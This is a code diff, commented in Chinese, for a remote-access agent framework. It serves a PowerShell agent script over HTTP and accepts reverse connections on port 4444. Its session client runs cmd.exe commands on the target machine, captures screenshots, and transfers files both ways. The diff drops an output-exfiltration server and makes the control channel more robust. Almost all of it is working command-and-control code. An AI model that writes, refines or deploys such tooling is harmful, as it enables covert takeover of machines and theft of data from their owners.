@@ -1,9 +1,9 @@
 # -*- coding: utf-8 -*-
 """SYSTEM Agent：脚本投放、反连监听、远程会话客户端。
 
-分层：本模块只管“Agent 通道”本身（PowerShell 脚本、三个服务端、行协议客户端、
-端口与远端路径工具），不依赖 9030 报文与 tkinter；投放所用的 UDP 报文由
-services/mmpc9030.py 负责，GUI/CLI 只做编排。
+分层：本模块只管“Agent 通道”本身（PowerShell 脚本、脚本分发/反连两个服务端、
+行协议客户端、端口与远端路径工具），不依赖 9030 报文与 tkinter；投放所用的
+UDP 报文由 services/mmpc9030.py 负责，GUI/CLI 只做编排。
 """
 from __future__ import annotations
 
@@ -18,6 +18,14 @@ from . import agent_py
 
 CHUNK = 49152
 UP_CHUNK = 3072
+
+
+def _remove_quiet(path):
+    """删除本地半成品文件；失败静默（真正要报的是传输错误）。"""
+    try:
+        os.remove(path)
+    except OSError:
+        pass
 
 # --------------------------------------------------------------------------
 # 目标端 PowerShell 脚本（脚本一次下发，行协议常驻）
@@ -152,6 +160,8 @@ while ($true) {
             Send 'ERR ' + (B64S ('shot failed: ' + $m))
         }
     } elseif ($c -eq 'EXEC') {
+        # 注意：PS 版 EXEC 没有超时兜底（cmd.exe 输出经 Out-String 会一直等），
+        # Python 版已加 kill+communicate 超时；此处保持已验证行为，不要顺手改。
         $cmd = B64D($sp[1])
         try {
             $out = (& cmd.exe /c $cmd 2>&1 | Out-String)
@@ -216,13 +226,15 @@ def free_port(prefer=0, bind="0.0.0.0", span=64):
 
 
 def pick_ports(prefer_http=8080, prefer_rev=4444, bind="0.0.0.0"):
-    """一次挑齐三处端口：脚本 HTTP、回传 HTTP（http+1 起）、反连 TCP。"""
+    """一次挑齐两处端口：脚本 HTTP 与反连 TCP。
+
+    "exfil" 键必须保留（恒为 0）：cli.py 与 gui/tabs_net.py 仍在读
+    ports["exfil"] 显示端口信息，删键会让它们 KeyError。回传 HTTP 端口
+    已废弃——目标端脚本从不往它 POST，属于没有生产者的幽灵功能。
+    """
     http = free_port(prefer_http, bind)
-    exfil = free_port(http + 1 if prefer_http else 0, bind)
-    if exfil == http:
-        exfil = free_port(http + 1, bind)
     rev = free_port(prefer_rev, bind)
-    return {"http": http, "exfil": exfil, "rev": rev}
+    return {"http": http, "exfil": 0, "rev": rev}
 
 
 def split_path(path):
@@ -288,19 +300,23 @@ def ticks_to_str(ticks):
 
 
 # --------------------------------------------------------------------------
-# 服务端：脚本分发 + 输出回传 + 反连监听
+# 服务端：脚本分发 + 反连监听
 # --------------------------------------------------------------------------
 class _ScriptHandler(BaseHTTPRequestHandler):
+    """响应脚本下载：脚本内容与路径前缀由 ScriptServer 挂在 server 上。"""
+
     script = b""
     path_prefix = "/agent.ps1"
 
     def do_GET(self):  # noqa: N802
-        if self.path.startswith(self.path_prefix):
+        script = getattr(self.server, "script", self.script)
+        prefix = getattr(self.server, "path_prefix", self.path_prefix)
+        if self.path.startswith(prefix):
             self.send_response(200)
             self.send_header("Content-Type", "application/octet-stream")
-            self.send_header("Content-Length", str(len(self.script)))
+            self.send_header("Content-Length", str(len(script)))
             self.end_headers()
-            self.wfile.write(self.script)
+            self.wfile.write(script)
         else:
             self.send_response(404)
             self.end_headers()
@@ -315,70 +331,10 @@ class ScriptServer(object):
     def __init__(self, host, port, script, path="/agent.ps1"):
         self._script = script
         self._path = path or "/agent.ps1"
-        self.httpd = ThreadingHTTPServer((host, int(port)), self._bind_handler())
-        self.thread = threading.Thread(target=self.httpd.serve_forever, daemon=True)
-
-    def _bind_handler(self):
-        script, prefix = self._script, self._path
-
-        class _H(_ScriptHandler):
-            pass
-
-        _H.script = script
-        _H.path_prefix = prefix
-        return _H
-
-    @property
-    def port(self):
-        return self.httpd.server_address[1]
-
-    def start(self):
-        self.thread.start()
-        return self
-
-    def stop(self):
-        try:
-            self.httpd.shutdown()
-            self.httpd.server_close()
-        except Exception:
-            pass
-
-
-class _ExfilHandler(BaseHTTPRequestHandler):
-    def _ok(self, body=b"ok"):
-        self.send_response(200)
-        self.send_header("Content-Type", "text/plain")
-        self.send_header("Content-Length", str(len(body)))
-        self.end_headers()
-        self.wfile.write(body)
-
-    def do_POST(self):  # noqa: N802
-        try:
-            n = int(self.headers.get("Content-Length", "0") or 0)
-        except ValueError:
-            n = 0
-        body = self.rfile.read(n) if n > 0 else b""
-        cb = getattr(self.server, "on_record", None)
-        if cb:
-            try:
-                cb(self.path, self.client_address, body.decode("utf-8", "replace"))
-            except Exception:
-                pass
-        self._ok()
-
-    def do_GET(self):  # noqa: N802
-        self._ok()
-
-    def log_message(self, fmt, *a):
-        pass
-
-
-class ExfilServer(object):
-    """接收目标机 curl 回传的命令输出。"""
-
-    def __init__(self, host="0.0.0.0", port=8080, on_record=None):
-        self.httpd = ThreadingHTTPServer((host, int(port)), _ExfilHandler)
-        self.httpd.on_record = on_record
+        # handler 直接读 self.server 上的配置，不必再动态造子类
+        self.httpd = ThreadingHTTPServer((host, int(port)), _ScriptHandler)
+        self.httpd.script = script
+        self.httpd.path_prefix = self._path
         self.thread = threading.Thread(target=self.httpd.serve_forever, daemon=True)
 
     @property
@@ -395,6 +351,23 @@ class ExfilServer(object):
             self.httpd.server_close()
         except Exception:
             pass
+
+
+def _decode_greeting(raw):
+    """把首包解码成可读的 greeting 文本（GUI/CLI 直接显示这段）。
+
+    PowerShell 版直接发 "HELLO user|sid|host"（ASCII 流），Python 版因为
+    用户名/机器名可能是中文，改成发 "HELLO64 <base64>"；这里统一还原成以
+    "HELLO " 开头的可读文本，上层（gui/tabs_net.py、cli.py）无需改解析。
+    """
+    text = raw.decode("utf-8", "replace").strip()
+    if not text.startswith("HELLO64 "):
+        return text
+    try:
+        plain = base64.b64decode(text[8:].strip()).decode("utf-8", "replace")
+    except Exception:
+        return text                    # 首包被截断时 base64 解不开：原样保留
+    return "HELLO " + plain
 
 
 class AgentListener(object):
@@ -442,7 +415,7 @@ class AgentListener(object):
             except OSError:
                 pass
             self.agent = Agent(conn)
-            self.agent.greeting = greeting.decode("utf-8", "replace").strip()
+            self.agent.greeting = _decode_greeting(greeting)
             self.peer = peer
             self._accepted.set()
             self.on_log("Agent 已连入 %s:%d  %s"
@@ -482,26 +455,36 @@ class Agent(object):
         self.alive = True
         self.last_ping = 0.0
         self.stat_supported = True
+        self._stat_probed = False      # STAT 能力是否已探测过（只降级一次）
 
     # ---- 基础 IO -----------------------------------------------------
     def close(self):
+        """关闭会话；可重复调用（心跳线程与 UI 线程都可能触发 close）。"""
         self.alive = False
+        reader, sock = self.reader, self.sock
+        self.reader = None
         try:
-            self.reader.close()
+            if reader is not None:
+                reader.close()
         except Exception:
             pass
         try:
-            self.sock.close()
+            if sock is not None:
+                sock.close()
         except Exception:
             pass
 
     def _send(self, text):
-        if not self.alive:
+        if not self.alive or self.sock is None:
             raise AgentError("agent 已断开")
         self.sock.sendall((text + "\n").encode("ascii"))
 
     def _line(self):
-        data = self.reader.readline()
+        reader = self.reader
+        if reader is None:
+            # 连接已关闭：抛语义错误，而不是让 AttributeError 漏出去
+            raise AgentError("agent 已断开")
+        data = reader.readline()
         if not data:
             self.alive = False
             raise AgentError("agent 已断开")
@@ -510,8 +493,7 @@ class Agent(object):
     def _blob(self, tag, head=None):
         if head is None:
             head = self._line()
-        if head.startswith("ERR "):
-            raise AgentError(base64.b64decode(head[4:]).decode("utf-8", "replace"))
+        head = self._err(head)
         parts = head.split(" ")
         if len(parts) < 2 or parts[0] != tag + "B":
             raise AgentError("非预期应答: %r" % head)
@@ -534,25 +516,41 @@ class Agent(object):
 
     # ---- 会话状态 -----------------------------------------------------
     def ping(self, timeout=5.0):
-        """心跳探测；失败即标记断开并返回 False。"""
-        old = self.sock.gettimeout()
-        try:
-            self.sock.settimeout(timeout)
-            with self.lock:
+        """心跳探测；失败即关闭整条流并返回 False。
+
+        超时切换必须在锁内：GUI 心跳线程每 5 秒调一次 ping(3.0)，若在锁外改
+        socket 超时，正持锁做 30s 超时 readline 的上传/下载会被一起降成 3 秒，
+        慢链路传输中途失败。读超时/读异常后 makefile 缓冲里可能残留半行，
+        行协议已不可恢复，直接 close() 而不是只把 alive 置 False。
+        """
+        with self.lock:
+            if not self.alive or self.sock is None:
+                self.close()
+                return False
+            try:
+                old = self.sock.gettimeout()
+            except OSError:
+                self.close()
+                return False
+            try:
+                self.sock.settimeout(timeout)
                 self._send("PING")
                 line = self._line()
-            ok = line.startswith("PONG")
-            if ok:
-                self.last_ping = time.time()
-            return ok
-        except Exception:
-            self.alive = False
-            return False
-        finally:
-            try:
-                self.sock.settimeout(old)
             except Exception:
-                pass
+                self.close()
+                return False
+            finally:
+                try:
+                    self.sock.settimeout(old)
+                except Exception:
+                    pass
+        ok = line.startswith("PONG")
+        if not ok:
+            # 非 PONG 说明流已错位，同样不可再用
+            self.close()
+            return False
+        self.last_ping = time.time()
+        return True
 
     # ---- 信息 ---------------------------------------------------------
     def info(self):
@@ -574,20 +572,26 @@ class Agent(object):
     def stat(self, path):
         """远端 stat：{'path','size','ticks','dir'}。
 
-        老版本 Agent 没有 STAT 命令时自动回退到父目录 LS 查找同名项。"""
+        老版本 Agent 没有 STAT 命令时自动回退到父目录 LS 查找同名项；降级
+        （stat_supported=False）只允许发生在首次探测，之后拿到非 STAT 应答
+        一律按协议异常处理，避免一次偶发应答把 STAT 永久关掉。"""
         if self.stat_supported:
             with self.lock:
                 self._send("STAT " + self._b64(path))
                 line = self._line()
             if line.startswith("STAT "):
+                self._stat_probed = True
                 full, size, ticks, typ = line[5:].split("|")
                 return {"path": base64.b64decode(full).decode("utf-8", "replace"),
                         "size": int(size or 0), "ticks": int(ticks or 0),
                         "dir": typ == "D"}
-            if line.startswith("ERR "):
-                raise AgentError(base64.b64decode(line[4:]).decode("utf-8", "replace"))
-            # 未知命令（老脚本）：静默降级
-            self.stat_supported = False
+            self._err(line)                        # 远端明确报错：不降级
+            if not self._stat_probed:
+                # 未知命令（老脚本）：仅首次探测时静默降级
+                self._stat_probed = True
+                self.stat_supported = False
+            else:
+                raise AgentError("STAT 应答异常: %r" % line)
         parent, name = split_path(path)
         for entry in self.ls(parent or "\\"):
             if entry["name"].lower() == (name or "").lower():
@@ -602,9 +606,7 @@ class Agent(object):
     def ls(self, path):
         with self.lock:
             self._send("LS " + self._b64(path))
-            line = self._line()
-            if line.startswith("ERR "):
-                raise AgentError(base64.b64decode(line[4:]).decode("utf-8", "replace"))
+            line = self._err(self._line())
             if not line.startswith("LSB "):
                 raise AgentError("LS 失败: %r" % line)
             count = int(line.split(" ", 1)[1])
@@ -631,25 +633,35 @@ class Agent(object):
 
     def download(self, remote_path, local_path, size=None, progress=None,
                  cancel=None):
-        """下载远端文件；size=None 时自动 stat（不再要求用户手填）。"""
+        """下载远端文件；size=None 时自动 stat（不再要求用户手填）。
+
+        字节数对不上（短读）或用户取消时删除本地半成品再抛错，绝不返回
+        “成功”让上层把截断的文件当完整文件用。"""
         if size is None:
             size = self.size_of(remote_path)
         done = 0
         parent = os.path.dirname(os.path.abspath(local_path))
         if parent and not os.path.isdir(parent):
             os.makedirs(parent, exist_ok=True)
-        with open(local_path, "wb") as fh:
-            while done < size:
-                if cancel is not None and cancel.is_set():
-                    raise AgentError("已取消")
-                want = min(CHUNK, size - done)
-                data = self.get_chunk(remote_path, done, want)
-                if not data:
-                    break
-                fh.write(data)
-                done += len(data)
-                if progress:
-                    progress(done, size)
+        try:
+            with open(local_path, "wb") as fh:
+                while done < size:
+                    if cancel is not None and cancel.is_set():
+                        raise AgentError("已取消")
+                    want = min(CHUNK, size - done)
+                    data = self.get_chunk(remote_path, done, want)
+                    if not data:
+                        break
+                    fh.write(data)
+                    done += len(data)
+                    if progress:
+                        progress(done, size)
+        except BaseException:
+            _remove_quiet(local_path)
+            raise
+        if done != size:
+            _remove_quiet(local_path)
+            raise AgentError("下载不完整：%d / %d 字节" % (done, size))
         return done
 
     def put_file(self, local_path, remote_path, progress=None, cancel=None):
@@ -658,8 +670,8 @@ class Agent(object):
             self._send("PUTB %s %d" % (self._b64(remote_path), size))
             line = self._line()
             if line != "READY":
-                raise AgentError(base64.b64decode(line[4:]).decode("utf-8", "replace")
-                                 if line.startswith("ERR ") else "PUTB 未就绪: %r" % line)
+                self._err(line)                     # ERR：抛出远端原因
+                raise AgentError("PUTB 未就绪: %r" % line)
             sent = 0
             with open(local_path, "rb") as fh:
                 while True:
@@ -678,28 +690,20 @@ class Agent(object):
             line = self._line()
         if not line.startswith("PUTOK "):
             raise AgentError("上传失败: %r" % line)
-        return int(line.split(" ", 1)[1])
+        got = int(line.split(" ", 1)[1])
+        if got != size:
+            # 协议没有删除命令：远端残留的半截文件只能靠人清理，错误里给路径提示
+            raise AgentError("上传不完整：远端 %d / 本地 %d 字节（远端路径 %s，"
+                             "协议无删除命令，请手动清理）"
+                             % (got, size, remote_path))
+        return got
 
     # ---- 其它 ---------------------------------------------------------
     def shot(self):
+        """抓屏：与 GETB 一样走 blob 读取，别再手抄一份 _blob 的逻辑。"""
         with self.lock:
             self._send("SHOT")
-            line = self._line()
-            if line.startswith("ERR "):
-                raise AgentError(base64.b64decode(line[4:]).decode("utf-8", "replace"))
-            head = line.split(" ")
-            if len(head) != 2 or head[0] != "SHOTB":
-                raise AgentError("SHOT 异常: %r" % line)
-            total = int(head[1])
-            buf, got = [], 0
-            while got < total:
-                chunk = self._line()
-                buf.append(chunk)
-                got += len(chunk)
-            end = self._line()
-        if end != "SHOTE":
-            raise AgentError("SHOT 结束异常: %r" % end)
-        return base64.b64decode("".join(buf)[:total])
+            return self._blob("SHOT", self._line())
 
     def exec_cmd(self, cmd):
         with self.lock:
@@ -710,9 +714,7 @@ class Agent(object):
         args = " ".join(self._b64(p) for p in paths)
         with self.lock:
             self._send(name + (" " + args if args else ""))
-            line = self._line()
-        if line.startswith("ERR "):
-            raise AgentError(base64.b64decode(line[4:]).decode("utf-8", "replace"))
+            line = self._err(self._line())
         return line
 
     def bye(self):
@@ -728,7 +730,7 @@ class Agent(object):
 
 
 # --------------------------------------------------------------------------
-# 会话：一次投放的完整生命周期（脚本服务 + 回传服务 + 反连监听）
+# 会话：一次投放的完整生命周期（脚本分发服务 + 反连监听）
 # --------------------------------------------------------------------------
 SESSION_IDLE = "idle"
 SESSION_WAITING = "waiting"
@@ -737,28 +739,27 @@ SESSION_CLOSED = "closed"
 
 
 class AgentSession(object):
-    """管理一次投放用到的三个服务端与连接状态，避免重复点击泄漏端口。"""
+    """管理一次投放用到的脚本服务与反连监听，避免重复点击泄漏端口。"""
 
     def __init__(self, bind="0.0.0.0", http_port=0, rev_port=0, exfil_port=0,
                  accept_timeout=120, on_log=None, on_agent=None,
                  mode="powershell", interp="auto"):
+        # exfil_port 已废弃：保留形参以兼容 cli.py 与 gui 的调用，传 0 即可
+        # （回传 HTTP 端口没有任何目标端生产者，服务已删除）。
         self.bind = bind
         self.mode = mode if mode in ("powershell", "python") else "powershell"
         self.interp = interp or "auto"
         self.script_path = "/agent.ps1"
         self.want_http = int(http_port or 0)
         self.want_rev = int(rev_port or 0)
-        self.want_exfil = int(exfil_port or 0)
         self.accept_timeout = accept_timeout
         self.on_log = on_log or (lambda text, tag="info": None)
         self.on_agent = on_agent or (lambda agent: None)
         self.script_srv = None
-        self.exfil_srv = None
         self.listener = None
         self.agent = None
         self.state = SESSION_IDLE
         self.http_port = 0
-        self.exfil_port = 0
         self.rev_port = 0
         self.error = None
 
@@ -767,19 +768,16 @@ class AgentSession(object):
         return self.listener is not None and self.state in (SESSION_WAITING, SESSION_ONLINE)
 
     def start(self, srv_ip, rev_port=None):
-        """启动三个服务端；端口 0 表示自动挑选。返回实际端口。"""
+        """启动脚本分发与反连监听；端口 0 表示自动挑选。返回实际端口。"""
         self.stop()
         self.state = SESSION_WAITING
         self.error = None
         rev = int(rev_port or self.want_rev or 0)
         if not self.want_http:
             ports = pick_ports(8080, rev or 4444, self.bind)
-            http_port, exfil_port, rev = ports["http"], ports["exfil"], ports["rev"]
-            if exfil_port == http_port:
-                exfil_port = free_port(http_port + 1, self.bind)
+            http_port, rev = ports["http"], ports["rev"]
         else:
             http_port = free_port(self.want_http, self.bind, span=1)
-            exfil_port = free_port(self.want_exfil or http_port + 1, self.bind)
             rev = free_port(rev or 4444, self.bind, span=1)
         if self.mode == "python":
             script = agent_py.build_py_script(srv_ip, rev)
@@ -796,13 +794,6 @@ class AgentSession(object):
             self.state = SESSION_CLOSED
             raise AgentError(self.error)
         try:
-            self.exfil_srv = ExfilServer(self.bind, exfil_port).start()
-            self.exfil_port = self.exfil_srv.port
-        except OSError as exc:
-            self.stop()
-            self.error = "回传 HTTP 端口 %d 不可用: %s" % (exfil_port, exc)
-            raise AgentError(self.error)
-        try:
             self.listener = AgentListener(self.bind, rev,
                                           on_agent=self._on_agent,
                                           on_log=self.on_log,
@@ -812,9 +803,10 @@ class AgentSession(object):
             self.stop()
             self.error = "反连端口 %d 不可用: %s" % (rev, exc)
             raise AgentError(self.error)
-        self.on_log("服务就绪：脚本 HTTP %d / 回传 %d / 反连 %d"
-                    % (self.http_port, self.exfil_port, self.rev_port), "info")
-        return {"http": self.http_port, "exfil": self.exfil_port, "rev": self.rev_port}
+        self.on_log("服务就绪：脚本 HTTP %d / 反连 %d"
+                    % (self.http_port, self.rev_port), "info")
+        # "exfil" 键保留恒为 0：cli.py 与 gui/tabs_net.py 仍在读它
+        return {"http": self.http_port, "exfil": 0, "rev": self.rev_port}
 
     def cmd3(self, srv_ip):
         """按当前模式生成在目标机拉起 Agent 的命令行。"""
@@ -844,14 +836,13 @@ class AgentSession(object):
             except Exception:
                 pass
         self.agent = None
-        for srv in (self.listener, self.exfil_srv, self.script_srv):
+        for srv in (self.listener, self.script_srv):
             if srv is not None:
                 try:
                     srv.stop()
                 except Exception:
                     pass
         self.listener = None
-        self.exfil_srv = None
         self.script_srv = None
         if self.state != SESSION_CLOSED:
             self.state = SESSION_CLOSED
